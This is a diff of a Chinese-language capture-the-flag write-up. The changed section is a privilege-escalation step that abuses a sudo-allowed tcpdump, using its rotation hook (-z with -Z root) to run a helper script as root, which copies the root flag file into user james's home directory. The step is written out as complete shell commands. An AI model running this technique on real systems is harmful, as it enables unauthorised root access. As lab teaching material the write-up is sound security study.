@@ -87,13 +87,25 @@ tcpdump 的几个选项共同形成了执行边界：
 
 在 james 的 home 目录创建一个普通 shell helper：
 
-    #!/bin/sh
-    cat /root/root.txt > /home/james/root.txt
-    chmod 0644 /home/james/root.txt
+```bash
+cat > /home/james/root-helper.sh <<'SH'
+#!/bin/sh
+cat /root/root.txt > /home/james/root.txt
+chown james:james /home/james/root.txt
+chmod 0600 /home/james/root.txt
+SH
+chmod 0755 /home/james/root-helper.sh
+```
 
 然后允许 tcpdump 完成一次轮转：
 
-    sudo /usr/sbin/tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /home/james/root-helper.sh -Z root
+```bash
+sudo /usr/sbin/tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /home/james/root-helper.sh -Z root &
+TCPDUMP_PID=$!
+sleep 1
+curl -fsS http://127.0.0.1/ >/dev/null
+wait "$TCPDUMP_PID"
+```
 
 为了触发本地 loopback 流量，可以在抓包开始后访问本机 HTTP 服务。轮转发生时，tcpdump 会调用 helper；helper 以 UID 0 执行，因此能够读取 root-only 文件并将其写入 james 可读取的位置。之后读取复制出来的文件即可取得 Root Flag。
 
